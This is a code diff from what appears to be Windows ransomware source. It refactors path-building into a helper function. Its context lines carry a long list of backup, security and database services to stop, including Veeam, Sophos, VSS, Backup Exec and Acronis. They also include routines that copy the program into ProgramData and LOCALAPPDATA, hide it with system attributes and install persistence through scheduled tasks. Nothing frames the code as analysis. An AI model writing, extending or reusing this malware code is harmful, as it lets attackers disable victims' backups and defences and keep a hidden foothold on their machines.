@@ -5,6 +5,7 @@
 #include "memory.h"
 #include "debug.h"
 #include "identity.h"
+#include "strblob.h"
 
 static const CHAR* services_to_stop[] = { "vss", "sql", "svc$", "memtas", "mepocs", "sophos", "veeam", "backup", "GxVss", "GxBlr", "GxFWD", "GxCVD", "GxCIMgr", "DefWatch", "ccEvtMgr", "ccSetMgr", "SavRoam", "RTVscan", "QBFCService", "QBIDPService", "Intuit.QuickBooks.FCS", "QBCFMonitorService", "YooBackup", "YooIT", "zhudongfangyu", "sophos", "stc_raw_agent", "VSNAPVSS", "VeeamTransportSvc", "VeeamDeploymentService", "VeeamNFSSvc", "veeam", "PDVFSService", "BackupExecVSSProvider", "BackupExecAgentAccelerator", "BackupExecAgentBrowser", "BackupExecDiveciMediaService", "BackupExecJobEngine", "BackupExecManagementService", "BackupExecRPCService", "AcrSch2Svc", "AcronisAgent", "CASAD2DWebSvc", "CAARCUpdateSvc" };
 
@@ -251,7 +252,7 @@ static BOOL _copy_self_to(const WCHAR* dir) {
     CreateDirectoryW(dir, 0);
     WCHAR dst[1024];
     lstrcpyW(dst, dir);
-    lstrcatW(dst, L"\\" ID_DROP);
+    _join(dst, ID_DROP);
     if (lstrcmpiW(self, dst) == 0) return TRUE;
     if (!CopyFileW(self, dst, FALSE)) return FALSE;
     SetFileAttributesW(dst, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
@@ -278,7 +279,7 @@ static void _task_create(const WCHAR* dst, const WCHAR* name, const WCHAR* sched
 
 static void _state_dir(WCHAR* out) {
     if (!GetEnvironmentVariableW(L"ProgramData", out, MAX_PATH)) out[0] = 0;
-    lstrcatW(out, L"\\" ID_SVC);
+    _join(out, ID_SVC);
 }
 
 void _install_persistence() {
@@ -289,16 +290,16 @@ void _install_persistence() {
 
     WCHAR p1[1024];
     lstrcpyW(p1, pd);
-    lstrcatW(p1, L"\\" ID_DROP);
+    _join(p1, ID_DROP);
 
     WCHAR p2[1024];
     p2[0] = 0;
     WCHAR la[MAX_PATH];
     if (GetEnvironmentVariableW(L"LOCALAPPDATA", la, MAX_PATH)) {
-        lstrcatW(la, L"\\" ID_SVC);
+        _join(la, ID_SVC);
         if (_copy_self_to(la)) {
             lstrcpyW(p2, la);
-            lstrcatW(p2, L"\\" ID_DROP);
+            _join(p2, ID_DROP);
         }
     }
 
